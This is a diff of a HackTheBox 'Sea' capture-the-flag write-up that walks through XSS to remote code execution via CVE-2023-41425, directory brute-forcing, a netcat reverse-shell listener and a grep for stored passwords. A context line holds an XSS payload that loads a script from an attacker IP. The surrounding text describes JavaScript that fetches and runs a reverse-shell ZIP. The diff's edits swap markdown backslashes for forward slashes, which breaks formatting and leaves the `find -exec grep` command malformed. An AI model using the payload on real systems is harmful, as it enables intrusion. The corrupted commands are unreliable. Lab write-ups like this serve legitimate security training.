@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Sea HackTheBox Easy Linux machine writeup covering XSS, LFI, CVE exploitation, and privilege escalation, with practical commands, foothold analysis, and privilege escalation notes.
 icon: linux
@@ -84,12 +84,12 @@ To resolve domain names into IP addresses via DNS, insert the domain name associ
 
 <figure><img src="../../../.gitbook/assets/image (1390).png" alt=""><figcaption></figcaption></figure>
 
-**Checking communications between the server and the site:**\
+**Checking communications between the server and the site:**/
 We found a part of the site dedicated to contacts. We check if the server is sending frames to this site.
 
 <figure><img src="../../../.gitbook/assets/image (1392).png" alt=""><figcaption></figcaption></figure>
 
-**Reception of a frame on our web server:**\
+**Reception of a frame on our web server:**/
 To capture this frame, we set up a simple HTTP server with Python:
 
 ```bash
@@ -98,7 +98,7 @@ python3 -m http.server 555
 
 <figure><img src="../../../.gitbook/assets/image (1391).png" alt=""><figcaption></figcaption></figure>
 
-**Intercepting the request with** [burpsuite ](../../../hacking-tools/burpsuite.md)**:**\
+**Intercepting the request with** [burpsuite ](../../../hacking-tools/burpsuite.md)**:**/
 We intercept the request with Burp Suite to analyze the communications.
 
 ## **Possible** [**SSRF**](../../../web/ssrf)**:**
@@ -111,21 +111,21 @@ We intercept the request with Burp Suite to analyze the communications.
 
 <figure><img src="../../../.gitbook/assets/image (1393).png" alt=""><figcaption></figcaption></figure>
 
-**Discovery of internal ports with Intruder:**\
+**Discovery of internal ports with Intruder:**/
 We use Burp Suite Intruder to perform a brute force attack and discover open internal ports.
 
 <figure><img src="../../../.gitbook/assets/image (1394).png" alt="" width="563"><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1395).png" alt=""><figcaption></figcaption></figure>
 
-**Filtering responses:**\
+**Filtering responses:**/
 We filter responses based on their size to identify which ones are relevant but all are the same.
 
 <figure><img src="../../../.gitbook/assets/image (1396).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability Wonder ([CSRF](../../../web-vulnerabilities/owasp-top-10-vulnerabilities/vulnerability-cross-site-request-forgery-csrf)): (XSS to RCE) <a href="#vulnerabilite-chamilo-gestionnaire-de-contenu" id="vulnerabilite-chamilo-gestionnaire-de-contenu"></a>
 
-**Directory search:**\
+**Directory search:**/
 We use Gobuster to search directories on the site:
 
 ```bash
@@ -136,7 +136,7 @@ This returns us the **/themes** directory with a 301 redirect code.
 
 <figure><img src="../../../.gitbook/assets/image (1397).png" alt=""><figcaption></figcaption></figure>
 
-**Exploring the themes directory:**\
+**Exploring the themes directory:**/
 We continue the search by adding the discovered path to the URL and exploring the **/themes** directory
 
 ```bash
@@ -147,7 +147,7 @@ We find the **/bike** subdirectory.
 
 <figure><img src="../../../.gitbook/assets/image (1398).png" alt=""><figcaption></figcaption></figure>
 
-**Filtering by File Extensions:**\
+**Filtering by File Extensions:**/
 We use _ffuf_ to filter files with certain extensions (php, html, png, etc.) in the **/bike** directory:
 
 ```bash
@@ -166,7 +166,7 @@ While searching for vulnerabilities related to this CMS, we discovered a flaw al
 
 {% embed url="https://github.com/prodigiousMind/CVE-2023-41425?tab=readme-ov-file" %}
 
-**JavaScript code to get a shell:**\
+**JavaScript code to get a shell:**/
 The following JavaScript code downloads a malicious ZIP file containing a reverse shell script and then executes it on the server:
 
 ```javascript
@@ -233,7 +233,7 @@ http://sea.htb/index.php?page=loginURL?"></form><script+src="http://10.10.14.89:
 
 <figure><img src="../../../.gitbook/assets/image (2268).png" alt=""><figcaption></figcaption></figure>
 
-**Listening with Netcat:**\
+**Listening with Netcat:**/
 We listen on port 4444:
 
 ```bash
@@ -262,7 +262,7 @@ stty rows 44 columns 184
 As user _www-data_, we will filter the content using the `find` command to search only for files containing the word "**password**" in the web server directory `/var/www/sea`.
 
 ```bash
-find /var/www/sea -type f -exec grep -Hn "password" {} \
+find /var/www/sea -type f -exec grep -Hn "password" {} /
 ```
 
 We find an encrypted password in the `database.js` file:
